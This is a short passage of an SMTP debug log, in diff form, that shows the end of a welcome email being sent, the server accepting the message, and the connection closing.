+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1wIKGE-0000000FKoV-20Sp
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
